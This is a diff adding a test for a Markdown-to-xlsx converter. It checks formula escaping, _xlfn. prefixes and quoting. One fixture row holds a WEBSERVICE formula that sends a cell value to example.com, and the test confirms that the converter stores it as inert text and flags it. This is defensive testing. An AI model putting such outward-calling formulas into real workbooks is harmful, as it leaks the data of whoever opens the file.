@@ -229,6 +229,19 @@ test('xlsx: formulas across sheets typed as Excel types their results, a newer f
   assert.equal((await makeFile('Fine.xlsx', 'Item,Cost\nRent,1200\nAll,=SUM(B2:B2)')).checks, '')
 })
 
+test('xlsx: a formula as written, its Markdown escapes undone; Excel\'s own functions, those after 2007 under _xlfn. but in quotes; one that reaches out is text and said, words only starting with "=" text (D119)', async () => {
+  const md = '## Model\n\n| Item | Value |\n| --- | --- |\n| Flow | -100 |\n| Flow | 60 |\n| Flow | 70 |\n| Return | =MIRR(B2:B4,0.05,0.08) |\n| Cost | =B2*170/1000*B3 |\n| Escaped | =B2\\*2 |\n'
+    + '| Most | =MAXIFS(B2:B4,B2:B4,">0") |\n| Quoted | =IF(B2>0,"IFS(","no") |\n| Fetched | =WEBSERVICE("https://example.com/?"&B2) |\n| Notes | === Notes === |\n'
+  assert.deepEqual(sheetsIn(md, 'x')[0].rows.slice(5, 7).map((row) => row[1]), ['=B2*170/1000*B3', '=B2*2'])
+  const file = await makeFile('Model.xlsx', md, { date: DATE })
+  const sheet = (await parts(file.bytes))['xl/worksheets/sheet1.xml']
+  for (const formula of ['MIRR\\(B2:B4,0\\.05,0\\.08\\)', 'B2\\*170\\/1000\\*B3', 'B2\\*2', '_xlfn\\.MAXIFS\\(B2:B4,B2:B4,&quot;&gt;0&quot;\\)', 'IF\\(B2&gt;0,&quot;IFS\\(&quot;,&quot;no&quot;\\)']) assert.match(sheet, new RegExp(`<f>${formula}</f>`))
+  // What reaches out, and words that only start with "=", are text; only the formula is said.
+  for (const ref of ['B10', 'B11']) assert.match(sheet, new RegExp(`<c r="${ref}" t="s"[^>]*><v>\\d+</v></c>`))
+  assert.match(String(file.checks), /Model!B10: =WEBSERVICE\("https:\/\/example\.com\/\?"&B2\)/)
+  assert.doesNotMatch(String(file.checks), /Notes/)
+})
+
 test('xlsx: the brain reads each formula with what it came to, across sheets, where reading past it gives its text back; written again, the same workbook (D119)', async () => {
   const content = '## Cash\n\n| Line | 2027 | 2028 |\n|---|---|---|\n| Sales | 1200 | 900 |\n| Costs | 1500 | 800 |\n| Cash | =B2-B3 | =C2-C3 |\n| Note | =IF(B4<0,"short","fine") | =B4/0 |\n\n'
     + '## Return\n\n| What | Value |\n|---|---|\n| Cash in 2027 | =Cash!B4 |\n| Today | =TODAY() |\n| Names | =A2&", "&A3 |\n| Same words | =B2-B3 |'
